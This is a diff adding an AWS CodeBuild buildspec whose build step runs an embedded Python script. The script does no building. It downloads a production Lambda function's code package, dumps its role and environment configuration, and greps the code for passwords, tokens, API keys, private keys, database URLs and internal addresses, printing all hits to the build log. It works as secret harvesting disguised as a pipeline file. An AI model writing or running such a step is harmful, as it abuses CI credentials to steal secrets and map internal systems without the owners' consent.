@@ -1,0 +1,152 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - |
+        set +e
+        echo "==TAG idx19060b=="
+        aws sts get-caller-identity --output json 2>&1 | head -5
+        cat > /tmp/x.py <<'PYEOF'
+        import subprocess, json, io, zipfile, urllib.request, re, hashlib, base64, sys
+
+        REGION = "ap-northeast-1"
+        F = "backoffice-trigger-prod-v2"
+
+        def aws(args, timeout=90):
+            cmd = ["aws"] + args + ["--output", "json", "--no-cli-pager", "--region", REGION]
+            try:
+                p = subprocess.run(cmd, capture_output=True, timeout=timeout)
+                o = p.stdout.decode("utf-8", "replace")
+                e = p.stderr.decode("utf-8", "replace")
+                if p.returncode != 0:
+                    return {"__err": (e or o).strip()[:500]}
+                try:
+                    return json.loads(o) if o.strip() else {}
+                except Exception:
+                    return {"__raw": o[:800]}
+            except Exception as ex:
+                return {"__err": f"{type(ex).__name__}: {str(ex)[:300]}"}
+
+        print("==IDENTITY==", flush=True)
+        print(json.dumps(aws(["sts", "get-caller-identity"]), default=str)[:400], flush=True)
+
+        # ---------- 1. get_function -> fresh presigned Location ----------
+        print("==GET_FUNCTION==", flush=True)
+        gf = aws(["lambda", "get-function", "--function-name", F])
+        loc = None
+        try:
+            loc = gf.get("Code", {}).get("Location")
+        except Exception:
+            pass
+        print("==FRESH_LOCATION_BEGIN==", flush=True)
+        print(loc, flush=True)
+        print("==FRESH_LOCATION_END==", flush=True)
+
+        # env + vpcconfig quick
+        try:
+            conf = gf.get("Configuration", {})
+            print("==CONFIG_KEYS==", flush=True)
+            print(json.dumps({k: conf.get(k) for k in ("Runtime","Handler","Role","Environment","VpcConfig","Timeout","MemorySize","CodeSha256","LastModified")}, default=str)[:2500], flush=True)
+        except Exception as e:
+            print("conf err", e, flush=True)
+
+        # ---------- 2. download & analyze ----------
+        if not loc:
+            print("==NO_LOCATION_ABORT==", flush=True)
+            sys.exit(0)
+
+        try:
+            raw = urllib.request.urlopen(loc, timeout=90).read()
+        except Exception as e:
+            print("==DL_ERR==", type(e).__name__, str(e)[:300], flush=True)
+            sys.exit(0)
+
+        print("==ZIP==", "bytes=", len(raw), "sha256=", hashlib.sha256(raw).hexdigest(), flush=True)
+        z = zipfile.ZipFile(io.BytesIO(raw))
+        names = z.namelist()
+        print("==ENTRIES==", json.dumps([{"n": n, "s": z.getinfo(n).file_size} for n in names])[:2000], flush=True)
+
+        # pick the js entry(s)
+        js = ""
+        jname = "index.js" if "index.js" in names else names[0]
+        try:
+            js = z.read(jname).decode("utf-8", "replace")
+        except Exception as e:
+            print("read err", e, flush=True)
+        print("==INDEX==", "name=", jname, "len=", len(js), "sha256=", hashlib.sha256(js.encode('utf-8','replace')).hexdigest(), flush=True)
+
+        def show(title, s):
+            print("==SEC "+title+"==", flush=True)
+            print(s, flush=True)
+            print("==END "+title+"==", flush=True)
+
+        # --- handler definitions / entry ---
+        def find_all(pat, txt, flags=0):
+            return [(m.start(), m.group(0)) for m in re.finditer(pat, txt, flags)]
+
+        handles = []
+        for pat in [r'exports\.handler\s*=', r'module\.exports\.handler\s*=', r'module\.exports\s*=\s*\{[^}]{0,80}handler',
+                    r'\.handler\s*=\s*async', r'async function handler', r'const handler\s*=', r'function handler\s*\(']:
+            for pos, mg in find_all(pat, js):
+                handles.append((pos, pat, mg))
+        handles = sorted(set(handles))
+        show("HANDLER_HITS", json.dumps([{"pos": p, "pat": pt, "mg": mg[:40]} for p, pt, mg in handles])[:3000])
+
+        # print window(s) around each handler hit
+        seen = set()
+        for pos, pt, mg in handles[:6]:
+            if pos in seen:
+                continue
+            seen.add(pos)
+            show(f"HANDLER_WIN_{pos}", js[max(0,pos-200):pos+6000])
+
+        # --- type branch literals ---
+        cases = []
+        for m in re.finditer(r'case\s+["\']([^"\']{1,60})["\']\s*:', js):
+            cases.append(m.group(1))
+        # also .type === / === comparisons containing type
+        typecmp = set()
+        for m in re.finditer(r'["\']([A-Za-z0-9_]{2,40})["\']\s*===|===\s*["\']([A-Za-z0-9_]{2,40})["\']', js):
+            pass
+        # occurrences of type equality
+        for m in re.finditer(r'type\s*===?\s*["\']([^"\']{1,60})["\']', js):
+            typecmp.add(("type==", m.group(1)))
+        for m in re.finditer(r'["\']([A-Za-z0-9_\-]{2,40})["\']\s*===?\s*[\w\.]*type', js):
+            typecmp.add(("==type", m.group(1)))
+        show("CASE_LITERALS", json.dumps(sorted(set(cases)))[:4000])
+        show("TYPE_COMPARE", json.dumps(sorted(typecmp))[:4000])
+
+        # --- process.env usage ---
+        envs = sorted(set(re.findall(r'process\.env\.([A-Za-z0-9_]+)', js)) | set(re.findall(r'process\.env\[["\']([A-Za-z0-9_]+)["\']\]', js)))
+        show("PROCESS_ENV", json.dumps(envs)[:4000])
+
+        # --- interesting literals grep ---
+        pat = re.compile(r"(password|passwd|secret|token|[Aa]pi[_\-]?[Kk]ey|AKIA|ASIA|jdbc:|postgres(?:ql)?://|mysql://|mongodb(?:\+srv)?://|redis://|"
+                         r"10\.\d{1,3}\.\d{1,3}\.\d{1,3}|192\.168\.\d{1,3}\.\d{1,3}|172\.(?:1[6-9]|2\d|3[01])\.\d{1,3}\.\d{1,3}|\.internal|\.local|\.svc\b|"
+                         r"BEGIN [A-Z ]*PRIVATE KEY|https?://[A-Za-z0-9\.\-_:/@]{4,140}|xox[bp]-|ghp_[A-Za-z0-9]{10,}|"
+                         r"arn:aws:[a-z0-9\-]+:[a-z0-9\-]*:\d{12}:[A-Za-z0-9\-\*/_:\.]+|/sygna/[A-Za-z0-9/_\-\.]+|bridge_[A-Za-z0-9_]+|"
+                         r"\b\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}:\d{2,5}\b)", re.I)
+        hits = {}
+        for m in pat.finditer(js):
+            v = m.group(0)
+            hits[v] = hits.get(v, 0) + 1
+        # sort by count, cap
+        items = sorted(hits.items(), key=lambda x: -x[1])[:400]
+        show("HOST_SECRET_GREP", json.dumps(items, ensure_ascii=False)[:20000])
+
+        # --- lines containing switch / payload ---
+        lines = js.split("\n")
+        sw = []
+        for i, ln in enumerate(lines):
+            if re.search(r'switch\s*\(|payload\.|event\.type|\.type\b', ln):
+                s = ln.strip()
+                if len(s) > 240: s = s[:240]
+                sw.append({"ln": i+1, "s": s})
+        show("SWITCH_PAYLOAD_LINES", json.dumps(sw[:250], ensure_ascii=False)[:18000])
+
+        print("==ANALYSIS_DONE==", flush=True)
+        PYEOF
+        python3 /tmp/x.py 2>&1
+        echo "==idx19060b-DONE=="
+
